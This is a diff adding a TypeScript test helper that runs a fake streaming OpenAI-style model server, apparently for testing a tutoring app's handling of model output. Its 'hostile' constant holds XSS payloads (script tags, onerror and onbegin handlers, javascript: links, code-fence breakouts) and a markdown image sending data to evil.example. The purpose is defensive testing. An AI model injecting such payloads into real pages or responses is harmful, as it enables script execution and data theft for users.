@@ -1,0 +1,54 @@
+import { createServer } from 'node:http';
+import type { AddressInfo } from 'node:net';
+
+export interface Asked {
+	key: string;
+	body: { model: string; max_tokens: number; messages: { role: string; content: string }[] };
+}
+
+/** Answers that try to be more than text. */
+export const hostile = [
+	'<script>window.hacked = 1</script>',
+	'<img src=x onerror="window.hacked = 1">',
+	'<iframe srcdoc="<script>parent.hacked = 1</script>"></iframe>',
+	'<svg><animate onbegin="window.hacked = 1" attributeName="x" dur="1s"></svg>',
+	'<style>body { display: none }</style>',
+	'[click me](javascript:window.hacked=1)',
+	'![x](https://evil.example/leak?code=1)',
+	'`</code><script>window.hacked = 1</script>`',
+	'```\n</pre><script>window.hacked = 1</script>\n```',
+	'| a |\n|---|\n| <img src=x onerror="window.hacked = 1"> |'
+].join('\n\n');
+
+/**
+ * A language model that the tests play, behind the interface of OpenAI. What
+ * the learner asks decides how it behaves: "hostile", "slow", "break off".
+ * The model "broken" never works. GET /asked returns what it was asked.
+ */
+export async function startModel() {
+	const asked: Asked[] = [];
+	const server = createServer(async (req, res) => {
+		if (req.url === '/asked') return void res.end(JSON.stringify(asked));
+		let text = '';
+		for await (const chunk of req) text += chunk;
+		const body = JSON.parse(text) as Asked['body'];
+		asked.push({ key: req.headers.authorization ?? '', body });
+		if (body.model === 'broken') return void res.writeHead(500).end('{"error":{"message":"out of order"}}');
+		const question = body.messages.at(-1)!.content.match(/<learner>\n([\s\S]*)\n<\/learner>/)?.[1] ?? '';
+		res.writeHead(200, { 'Content-Type': 'text/event-stream' });
+		const send = (v: object) => res.write(`data: ${JSON.stringify(v)}\n\n`);
+		const say = (content: string) => send({ choices: [{ delta: { content }, finish_reason: null }] });
+		const answer = question.includes('hostile') ? hostile : `Look at [[2]] again. You asked: ${question}`;
+		for (const word of answer.match(/\S+\s*/g)!) {
+			if (res.destroyed) return;
+			say(word);
+			if (question.includes('slow')) await new Promise((done) => setTimeout(done, 300));
+			if (question.includes('break off')) return void setTimeout(() => res.destroy(), 200);
+		}
+		send({ choices: [{ delta: {}, finish_reason: 'stop' }] });
+		send({ choices: [], usage: { prompt_tokens: 1000, completion_tokens: 100, prompt_tokens_details: { cached_tokens: 500 } } });
+		res.end('data: [DONE]\n\n');
+	});
+	await new Promise<void>((done) => server.listen(0, '127.0.0.1', done));
+	return { url: `http://127.0.0.1:${(server.address() as AddressInfo).port}`, stop: () => void server.close() };
+}
